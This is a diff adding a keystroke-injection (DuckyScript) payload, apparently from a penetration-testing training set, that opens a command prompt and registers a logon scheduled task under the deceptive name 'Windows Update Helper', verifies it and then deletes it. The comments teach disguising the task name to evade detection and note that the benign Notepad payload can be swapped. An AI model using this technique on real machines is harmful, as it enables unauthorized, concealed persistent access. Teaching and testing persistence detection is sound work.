@@ -1,0 +1,45 @@
+REM ============================================================
+REM  06 PERSISTENCE  -  intermediate
+REM ============================================================
+REM   What it proves: access survives a reboot, without admin.
+REM
+REM   ATTACKER VIEW: a session that dies when the machine restarts
+REM   is a demo. Persistence is what separates "I got in" from
+REM   "I keep getting in". A scheduled task in the user's own
+REM   context needs no elevation and no UAC prompt, which is why it
+REM   is the first choice.
+REM
+REM   This registers a task that runs Notepad at every logon. It is
+REM   visible, harmless and reversible - a demonstration, not a
+REM   backdoor. Swap the payload line to see how little changes.
+REM ============================================================
+
+DELAY 1500
+GUI r
+DELAY 700
+STRING cmd
+DELAY 500
+ENTER
+DELAY 900
+
+STRINGLN schtasks /create /tn "Windows Update Helper" /tr "notepad.exe" /sc onlogon /f
+DELAY 1500
+
+REM confirm it exists - this output is the evidence
+STRINGLN schtasks /query /tn "Windows Update Helper" /v /fo LIST | findstr /C:"TaskName" /C:"Status" /C:"Task To Run"
+DELAY 1200
+
+REM ------------------------------------------------------------
+REM   The name matters. "Windows Update Helper" will not be
+REM   questioned. "vajra-task" will be deleted within the hour.
+REM   That single choice is the difference between a real
+REM   persistence test and a self-reporting one.
+REM ------------------------------------------------------------
+
+REM ------------------------------------------------------------
+REM   CLEAN UP - always. A tester who leaves persistence behind is
+REM   worse than the thing they were hired to find.
+REM   ------------------------------------------------------------
+STRINGLN schtasks /delete /tn "Windows Update Helper" /f
+DELAY 800
+STRINGLN exit
